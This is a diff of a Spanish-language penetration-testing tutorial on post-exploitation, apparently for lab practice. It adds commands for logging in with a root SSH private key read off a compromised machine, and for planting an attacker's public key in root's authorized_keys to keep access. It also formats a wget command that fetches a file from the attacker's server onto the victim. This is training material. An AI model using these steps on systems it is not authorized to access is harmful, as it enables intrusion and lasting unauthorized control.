@@ -505,6 +505,12 @@ Finalmente, discutamos las claves SSH, Si durante un ejercicio nos damos cuenta 
 
 Si podemos leer el /root/.ssh/ y puede leer el archivo id_rsa, podemos copiarlo en nuestra máquina y usar el parametro -i para iniciar sesión usando este archivo:
 
+`$> nano id_rsa `
+
+`$> chmod 600 id_rsa`
+
+`$> ssh [user]@[ip] -i id_rsa`
+
 ![image](https://user-images.githubusercontent.com/115948997/226434877-e005a2e1-6e9d-41b5-967e-3f3fd39301ef.png)
 
 **Nota: Tenga en cuenta que utilizamos el comando 'chmod 600 id_rsa' en la clave después de crearla en nuestro equipo para cambiar los permisos del archivo para que sean más restrictivos. Si las claves ssh tienen permisos laxos, es decir, quizás leídas por otras personas, el servidor ssh les impediría trabajar.**
@@ -514,6 +520,8 @@ Esta técnica se utiliza generalmente para obtener acceso ssh después de obtene
 
 Primero debemos crear una nueva clave con ssh-keygen y el indicador -f para especificar el archivo de salida:
 
+`$> ssh-keygen -f key`
+
 ![image](https://user-images.githubusercontent.com/115948997/226436051-ab2b6e74-e556-4d3f-bba7-8aec9ab1f4a9.png)
 
 Esto nos dará dos archivos: key (que usaremos con ssh -i) y key.pub, que copiaremos en la máquina remota. Vamos a copiar key.pub, luego en la máquina remota, lo agregaremos a /root/. ssh/authorized_keys:
@@ -521,6 +529,8 @@ Esto nos dará dos archivos: key (que usaremos con ssh -i) y key.pub, que copiar
 ![image](https://user-images.githubusercontent.com/115948997/226436383-dcb0b160-65fe-4b48-bccb-842a6f9c0536.png)
 
 Ahora, el servidor remoto debería permitirnos iniciar sesión como ese usuario usando nuestra clave privada:
+
+`$> ssh user@[ip] -i key `
 
 ![image](https://user-images.githubusercontent.com/115948997/226436465-7901c362-1e02-454b-a7d4-406469bbd94d.png)
 
@@ -544,7 +554,7 @@ Primero, debemos entrar en el directorio que contiene el archivo que necesitamos
 
 Ahora que hemos configurado un servidor de escucha en nuestra máquina, podemos descargar el archivo en el host remoto en el que tenemos la ejecución de código utilizando el comando Wget:
 
-wget http://[ip-local]:8000/archivo.txt
+`wget http://[ip-local]:8000/archivo.txt`
 
 ![image](https://user-images.githubusercontent.com/115948997/226440643-82f48f12-2f32-4fb0-b753-353197a0e698.png)
 
